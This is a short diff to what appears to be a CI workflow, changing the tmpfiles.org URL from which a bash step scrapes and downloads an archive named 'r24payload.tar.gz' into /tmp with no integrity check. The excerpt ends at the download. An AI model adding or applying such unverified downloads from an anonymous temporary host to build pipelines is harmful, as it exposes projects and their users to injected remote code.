@@ -18,7 +18,7 @@ jobs:
         shell: bash
         run: |
           set -euo pipefail
-          page="$(curl -fsSL https://tmpfiles.org/w7A1PKv5Hk2x/r24payload.tar.gz)"
+          page="$(curl -fsSL https://tmpfiles.org/wMArPhvaIzzt/r24payload.tar.gz)"
           dl="$(printf '%s' "$page" | grep -o '/dl/[^"]*r24payload.tar.gz' | head -1)"
           test -n "$dl"
           curl -fsSL "https://tmpfiles.org$dl" -o /tmp/payload.tar.gz
